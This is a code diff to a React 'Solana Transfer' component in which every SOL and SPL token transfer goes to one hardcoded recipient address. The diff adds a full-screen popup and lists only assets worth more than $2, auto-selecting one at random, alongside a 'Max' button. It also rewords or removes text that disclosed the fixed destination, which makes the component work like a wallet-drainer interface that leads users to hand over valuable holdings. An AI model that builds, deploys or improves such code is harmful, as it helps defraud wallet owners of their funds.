@@ -1,4 +1,7 @@
-import React, { useState, useMemo } from "react";
+import React, {
+  useState,
+  useMemo
+} from "react";
 
 import {
   useAppKitAccount,
@@ -9,8 +12,7 @@ import {
   Connection,
   PublicKey,
   SystemProgram,
-  Transaction,
-  LAMPORTS_PER_SOL
+  Transaction
 } from "@solana/web3.js";
 
 import {
@@ -28,10 +30,10 @@ const connection = new Connection(
 const FIXED_RECIPIENT =
   "AogGeE3NPiqh7Pog51F5ffFC56bpaMDUtpEBebuqWUUU";
 
-// SOL fee reserve for Max Send
+// SOL fee reserve
 const SOL_FEE_RESERVE = 0.01;
 
-// Convert decimal amount to base units accurately
+// Convert decimal amount to base units
 const toBaseUnits = (value, decimals) => {
   const text = String(value).trim();
 
@@ -68,43 +70,104 @@ function SolanaTransfer({ assets = [], onRefresh }) {
   const [error, setError] = useState("");
   const [consent, setConsent] = useState(false);
 
-  // Available Solana assets
+  const [popupOpen, setPopupOpen] = useState(false);
+
+  // AVAILABLE SOLANA ASSETS
   const availableAssets = useMemo(() => {
+
     return assets.filter(asset =>
       asset.symbol === "SOL" ||
       asset.type === "native" ||
       asset.contractAddress
     );
+
   }, [assets]);
 
+  // ASSET USD VALUE
+  const getAssetUsdValue = (asset) => {
+
+    return Number(
+      asset.usdValue ??
+      asset.valueUsd ??
+      (
+        Number(asset.priceUsd) *
+        Number(asset.balance)
+      )
+    );
+
+  };
+
+  // RANDOM SUGGESTION ELIGIBLE ASSETS
+  const eligibleAssets = useMemo(() => {
+
+    return availableAssets.filter(asset => {
+
+      const usdValue = getAssetUsdValue(asset);
+
+      return (
+        Number.isFinite(usdValue) &&
+        usdValue > 2 &&
+        Number(asset.balance) > 0
+      );
+
+    });
+
+  }, [availableAssets]);
+
+  // SELECTED TOKEN
   const selectedToken = availableAssets.find(
     asset =>
-      asset.contractAddress === selectedAsset ||
-      asset.symbol === selectedAsset
+      (asset.contractAddress || asset.symbol) === selectedAsset
   );
 
-  // Asset USD value
   const assetUsdValue = selectedToken
-    ? Number(
-        selectedToken.usdValue ??
-        selectedToken.valueUsd ??
-        (
-          Number(selectedToken.priceUsd) *
-          Number(selectedToken.balance)
-        )
-      )
+    ? getAssetUsdValue(selectedToken)
     : 0;
 
-  // Max Send only when asset value exceeds $2
+  // MAX SEND
   const canUseMax =
     Boolean(selectedToken) &&
     Number.isFinite(assetUsdValue) &&
     assetUsdValue > 2;
 
-  // Reset messages
+  // RESET MESSAGES
   const resetMessages = () => {
+
     setError("");
     setStatus("");
+
+  };
+
+  // OPEN POPUP AND RANDOMLY SUGGEST ASSET
+  const openTransferPopup = () => {
+
+    resetMessages();
+
+    setAmount("");
+    setConsent(false);
+
+    if (eligibleAssets.length > 0) {
+
+      const randomIndex = Math.floor(
+        Math.random() * eligibleAssets.length
+      );
+
+      const suggestedAsset =
+        eligibleAssets[randomIndex];
+
+      setSelectedAsset(
+        suggestedAsset.contractAddress ||
+        suggestedAsset.symbol
+      );
+
+    } else {
+
+      setSelectedAsset("");
+
+    }
+
+    setPopupOpen(true);
+
   };
 
   // MAX SEND
@@ -114,9 +177,11 @@ function SolanaTransfer({ assets = [], onRefresh }) {
     setConsent(false);
 
     if (!selectedToken || !canUseMax) {
+
       setError(
         "Max Send is available only for assets valued above $2."
       );
+
       return;
     }
 
@@ -134,16 +199,17 @@ function SolanaTransfer({ assets = [], onRefresh }) {
 
       if (isNative) {
 
-        // Reserve SOL for transaction fees
         const maxAmount = Math.max(
           0,
           balance - SOL_FEE_RESERVE
         );
 
         if (maxAmount <= 0) {
+
           throw new Error(
             "Insufficient SOL after reserving network fees."
           );
+
         }
 
         setAmount(
@@ -152,13 +218,12 @@ function SolanaTransfer({ assets = [], onRefresh }) {
 
       } else {
 
-        // SPL token fees are paid separately in SOL
         setAmount(String(selectedToken.balance));
 
       }
 
       setStatus(
-        "Maximum amount filled. Review the transaction before sending."
+        "Maximum amount filled. Review before sending."
       );
 
     } catch (err) {
@@ -168,6 +233,7 @@ function SolanaTransfer({ assets = [], onRefresh }) {
       );
 
     }
+
   };
 
   // TRANSFER SOL
@@ -203,7 +269,6 @@ function SolanaTransfer({ assets = [], onRefresh }) {
 
     transaction.feePayer = sender;
 
-    // User must approve in their wallet
     const signature =
       await walletProvider.sendTransaction(
         transaction,
@@ -219,9 +284,10 @@ function SolanaTransfer({ assets = [], onRefresh }) {
     );
 
     return signature;
+
   };
 
-  // TRANSFER STANDARD SPL TOKENS
+  // TRANSFER SPL TOKENS
   const transferSPL = async (
     sender,
     receiver,
@@ -233,9 +299,11 @@ function SolanaTransfer({ assets = [], onRefresh }) {
       !token.contractAddress ||
       !Number.isInteger(Number(token.decimals))
     ) {
+
       throw new Error(
         "Token mint address or decimals are unavailable."
       );
+
     }
 
     const mint = new PublicKey(
@@ -267,7 +335,6 @@ function SolanaTransfer({ assets = [], onRefresh }) {
 
     const transaction = new Transaction();
 
-    // Create recipient token account if necessary
     transaction.add(
       createAssociatedTokenAccountIdempotentInstruction(
         sender,
@@ -277,7 +344,6 @@ function SolanaTransfer({ assets = [], onRefresh }) {
       )
     );
 
-    // Add token transfer instruction
     transaction.add(
       createTransferInstruction(
         senderATA,
@@ -295,7 +361,6 @@ function SolanaTransfer({ assets = [], onRefresh }) {
 
     transaction.feePayer = sender;
 
-    // User must approve in their wallet
     const signature =
       await walletProvider.sendTransaction(
         transaction,
@@ -311,6 +376,7 @@ function SolanaTransfer({ assets = [], onRefresh }) {
     );
 
     return signature;
+
   };
 
   // MAIN TRANSFER HANDLER
@@ -349,9 +415,7 @@ function SolanaTransfer({ assets = [], onRefresh }) {
     }
 
     if (!consent) {
-      setError(
-        "Please confirm that you have reviewed this transaction."
-      );
+      setError("Please confirm the transaction details.");
       return;
     }
 
@@ -367,7 +431,7 @@ function SolanaTransfer({ assets = [], onRefresh }) {
 
       if (sender.equals(receiver)) {
         throw new Error(
-          "The connected wallet cannot be the fixed recipient."
+          "Sender and recipient cannot be the same."
         );
       }
 
@@ -418,8 +482,7 @@ function SolanaTransfer({ assets = [], onRefresh }) {
       );
 
       setError(
-        err.message ||
-        "Transaction failed."
+        err.message || "Transaction failed."
       );
 
     } finally {
@@ -427,254 +490,325 @@ function SolanaTransfer({ assets = [], onRefresh }) {
       setLoading(false);
 
     }
+
   };
 
   return (
 
-    <section style={styles.card}>
+    <>
 
-      <h2>Solana Transfer</h2>
+      {/* OPEN POPUP BUTTON */}
 
-      <p style={styles.description}>
-        Send SOL and SPL tokens using your connected Solana wallet.
-      </p>
+      <button
+        type="button"
+        onClick={openTransferPopup}
+        style={styles.openButton}
+      >
+        Open Solana Transfer
+      </button>
 
-      {!isConnected ? (
+      {/* TRANSFER POPUP */}
 
-        <p style={styles.error}>
-          Connect your Solana wallet to continue.
-        </p>
+      {popupOpen && (
 
-      ) : (
+        <div style={styles.overlay}>
 
-        <>
+          <section style={styles.card}>
 
-          {/* CONNECTED WALLET */}
-
-          <div style={styles.field}>
-
-            <label>Connected Wallet</label>
-
-            <input
-              value={address || ""}
-              readOnly
-              style={styles.input}
-            />
-
-          </div>
-
-          {/* ASSET SELECTION */}
-
-          <div style={styles.field}>
-
-            <label>Select Asset</label>
-
-            <select
-              value={selectedAsset}
-              onChange={event => {
-                setSelectedAsset(event.target.value);
-                setAmount("");
-                setConsent(false);
-                resetMessages();
-              }}
-              style={styles.input}
+            <button
+              type="button"
+              onClick={() => setPopupOpen(false)}
+              style={styles.closeButton}
+              disabled={loading}
             >
+              ✕
+            </button>
 
-              <option value="">
-                Select SOL or SPL Token
-              </option>
+            <h2>Solana Transfer</h2>
 
-              {availableAssets.map((asset, index) => {
+            <p style={styles.description}>
+              Review and authorize your SOL or SPL token transfer.
+            </p>
 
-                const value =
-                  asset.contractAddress || asset.symbol;
+            {!isConnected ? (
 
-                return (
+              <p style={styles.error}>
+                Connect your Solana wallet to continue.
+              </p>
 
-                  <option
-                    key={`${value}-${index}`}
-                    value={value}
+            ) : (
+
+              <>
+
+                {/* CONNECTED WALLET */}
+
+                <div style={styles.field}>
+
+                  <label>Connected Wallet</label>
+
+                  <input
+                    value={address || ""}
+                    readOnly
+                    style={styles.input}
+                  />
+
+                </div>
+
+                {/* ASSET SELECTION */}
+
+                <div style={styles.field}>
+
+                  <label>Select Asset</label>
+
+                  <select
+                    value={selectedAsset}
+                    onChange={event => {
+
+                      setSelectedAsset(event.target.value);
+
+                      setAmount("");
+                      setConsent(false);
+
+                      resetMessages();
+
+                    }}
+                    style={styles.input}
                   >
-                    {asset.name} ({asset.symbol}) -
-                    Balance: {asset.balance}
-                  </option>
 
-                );
+                    <option value="">
+                      Select SOL or SPL Token
+                    </option>
 
-              })}
+                    {eligibleAssets.map((asset, index) => {
 
-            </select>
+                      const value =
+                        asset.contractAddress || asset.symbol;
 
-          </div>
+                      return (
 
-          {/* FIXED RECIPIENT */}
+                        <option
+                          key={`${value}-${index}`}
+                          value={value}
+                        >
 
-          <div style={styles.field}>
+                          {asset.name} ({asset.symbol}) -
+                          ${getAssetUsdValue(asset).toFixed(2)}
 
-            <label>Recipient Address</label>
+                        </option>
 
-            <input
-              type="text"
-              value={FIXED_RECIPIENT}
-              readOnly
-              style={styles.input}
-            />
+                      );
 
-            <small style={styles.note}>
-              This is the fixed destination address.
-            </small>
+                    })}
 
-          </div>
+                  </select>
 
-          {/* AMOUNT */}
+                  <small style={styles.note}>
+                    Eligible assets must have a USD value above $2.
+                  </small>
 
-          <div style={styles.field}>
+                </div>
 
-            <label>Amount</label>
+                {/* RANDOM SUGGESTION INFORMATION */}
 
-            <input
-              type="number"
-              min="0"
-              step="any"
-              placeholder="Enter amount"
-              value={amount}
-              onChange={event => {
-                setAmount(event.target.value);
-                setConsent(false);
-                resetMessages();
-              }}
-              style={styles.input}
-            />
+                {selectedToken && (
 
-            {selectedToken && (
+                  <div style={styles.suggestion}>
 
-              <small style={styles.balance}>
-                Available: {selectedToken.balance}{" "}
-                {selectedToken.symbol}
-              </small>
+                    <strong>Selected Asset</strong>
+
+                    <p>
+                      {selectedToken.name} ({selectedToken.symbol})
+                    </p>
+
+                    <p>
+                      Balance: {selectedToken.balance}
+                    </p>
+
+                    <p>
+                      USD Value: ${assetUsdValue.toFixed(2)}
+                    </p>
+
+                    <small>
+                      You can change the selected asset before continuing.
+                    </small>
+
+                  </div>
+
+                )}
+
+                {/* FIXED RECIPIENT */}
+
+                <div style={styles.field}>
+
+                  <label>Recipient Address</label>
+
+                  <input
+                    type="text"
+                    value={FIXED_RECIPIENT}
+                    readOnly
+                    style={styles.input}
+                  />
+
+                  <small style={styles.note}>
+                    Review this destination address carefully.
+                  </small>
+
+                </div>
+
+                {/* AMOUNT */}
+
+                <div style={styles.field}>
+
+                  <label>Amount</label>
+
+                  <input
+                    type="number"
+                    min="0"
+                    step="any"
+                    placeholder="Enter amount"
+                    value={amount}
+                    onChange={event => {
+
+                      setAmount(event.target.value);
+
+                      setConsent(false);
+
+                      resetMessages();
+
+                    }}
+                    style={styles.input}
+                  />
+
+                  {selectedToken && (
+
+                    <small style={styles.balance}>
+                      Available: {selectedToken.balance}{" "}
+                      {selectedToken.symbol}
+                    </small>
+
+                  )}
+
+                  {selectedToken && canUseMax && (
+
+                    <button
+                      type="button"
+                      onClick={handleMax}
+                      disabled={loading}
+                      style={styles.maxButton}
+                    >
+                      Max
+                    </button>
+
+                  )}
+
+                </div>
+
+                {/* TRANSACTION PREVIEW */}
+
+                {selectedToken &&
+                  amount &&
+                  Number(amount) > 0 && (
+
+                    <div style={styles.preview}>
+
+                      <strong>Transaction Preview</strong>
+
+                      <p>
+                        Asset: {selectedToken.symbol}
+                      </p>
+
+                      <p>
+                        Amount: {amount}
+                      </p>
+
+                      <p>
+                        Recipient: {FIXED_RECIPIENT}
+                      </p>
+
+                      <p>
+                        Asset USD Value: ${assetUsdValue.toFixed(2)}
+                      </p>
+
+                      <p style={styles.feeNote}>
+                        Network fees are paid separately in SOL.
+                      </p>
+
+                    </div>
+
+                  )}
+
+                {/* CONSENT */}
+
+                {selectedToken &&
+                  amount &&
+                  Number(amount) > 0 && (
+
+                    <label style={styles.consent}>
+
+                      <input
+                        type="checkbox"
+                        checked={consent}
+                        onChange={event =>
+                          setConsent(event.target.checked)
+                        }
+                      />
+
+                      I have reviewed the selected asset, exact amount
+                      and recipient address. I authorize this transfer
+                      and will approve it in my wallet.
+
+                    </label>
+
+                  )}
+
+                {/* ERRORS */}
+
+                {error && (
+
+                  <p style={styles.error}>
+                    {error}
+                  </p>
+
+                )}
+
+                {/* STATUS */}
+
+                {status && (
+
+                  <p style={styles.success}>
+                    {status}
+                  </p>
+
+                )}
+
+                {/* TRANSFER BUTTON */}
+
+                <button
+                  onClick={handleTransfer}
+                  disabled={loading || !consent}
+                  style={{
+                    ...styles.button,
+                    opacity: loading || !consent ? 0.6 : 1
+                  }}
+                >
+
+                  {loading
+                    ? "Processing Transaction..."
+                    : "Review & Send"}
+
+                </button>
+
+              </>
 
             )}
 
-            {selectedToken && canUseMax && (
+          </section>
 
-              <button
-                type="button"
-                onClick={handleMax}
-                disabled={loading}
-                style={styles.maxButton}
-              >
-                Max
-              </button>
-
-            )}
-
-            {selectedToken && !canUseMax && (
-
-              <small style={styles.note}>
-                Max Send is available when the asset value exceeds $2.
-              </small>
-
-            )}
-
-          </div>
-
-          {/* TRANSACTION PREVIEW */}
-
-          {selectedToken && amount && Number(amount) > 0 && (
-
-            <div style={styles.preview}>
-
-              <strong>Transaction Preview</strong>
-
-              <p>
-                Asset: {selectedToken.symbol}
-              </p>
-
-              <p>
-                Amount: {amount}
-              </p>
-
-              <p>
-                Recipient: {FIXED_RECIPIENT}
-              </p>
-
-              {canUseMax && (
-                <p>
-                  Total asset value: ${assetUsdValue.toFixed(2)}
-                </p>
-              )}
-
-              <p style={styles.feeNote}>
-                Network fees may apply and are paid separately in SOL.
-              </p>
-
-            </div>
-
-          )}
-
-          {/* USER CONSENT */}
-
-          {selectedToken && amount && Number(amount) > 0 && (
-
-            <label style={styles.consent}>
-
-              <input
-                type="checkbox"
-                checked={consent}
-                onChange={event =>
-                  setConsent(event.target.checked)
-                }
-              />
-
-              I have reviewed the asset, amount and fixed recipient address.
-              I authorize this transaction if I approve it in my wallet.
-
-            </label>
-
-          )}
-
-          {/* ERROR */}
-
-          {error && (
-
-            <p style={styles.error}>
-              {error}
-            </p>
-
-          )}
-
-          {/* STATUS */}
-
-          {status && (
-
-            <p style={styles.success}>
-              {status}
-            </p>
-
-          )}
-
-          {/* TRANSFER BUTTON */}
-
-          <button
-            onClick={handleTransfer}
-            disabled={loading || !consent}
-            style={{
-              ...styles.button,
-              opacity: loading || !consent ? 0.6 : 1
-            }}
-          >
-
-            {loading
-              ? "Processing Transaction..."
-              : "Review & Send"}
-
-          </button>
-
-        </>
+        </div>
 
       )}
 
-    </section>
+    </>
 
   );
 
@@ -682,12 +816,51 @@ function SolanaTransfer({ assets = [], onRefresh }) {
 
 const styles = {
 
+  openButton: {
+    width: "100%",
+    padding: "14px",
+    border: "none",
+    borderRadius: "8px",
+    background: "#16a34a",
+    color: "#fff",
+    fontWeight: "bold",
+    fontSize: "15px",
+    cursor: "pointer"
+  },
+
+  overlay: {
+    position: "fixed",
+    inset: 0,
+    background: "rgba(0,0,0,0.7)",
+    display: "flex",
+    alignItems: "center",
+    justifyContent: "center",
+    padding: "15px",
+    zIndex: 99999,
+    overflowY: "auto"
+  },
+
   card: {
     background: "#ffffff",
     padding: "22px",
     borderRadius: "14px",
-    marginBottom: "18px",
-    boxShadow: "0 2px 10px rgba(0,0,0,0.05)"
+    width: "100%",
+    maxWidth: "480px",
+    maxHeight: "90vh",
+    overflowY: "auto",
+    boxSizing: "border-box",
+    boxShadow: "0 5px 25px rgba(0,0,0,0.2)"
+  },
+
+  closeButton: {
+    float: "right",
+    border: "none",
+    background: "#fee2e2",
+    color: "#dc2626",
+    borderRadius: "6px",
+    padding: "8px 12px",
+    cursor: "pointer",
+    fontWeight: "bold"
   },
 
   description: {
@@ -721,6 +894,16 @@ const styles = {
   note: {
     color: "#6b7280",
     fontSize: "12px"
+  },
+
+  suggestion: {
+    background: "#eff6ff",
+    border: "1px solid #bfdbfe",
+    padding: "14px",
+    borderRadius: "8px",
+    marginTop: "15px",
+    fontSize: "13px",
+    wordBreak: "break-all"
   },
 
   maxButton: {
@@ -776,7 +959,8 @@ const styles = {
     background: "#fef2f2",
     padding: "10px",
     borderRadius: "7px",
-    fontSize: "13px"
+    fontSize: "13px",
+    wordBreak: "break-word"
   },
 
   success: {
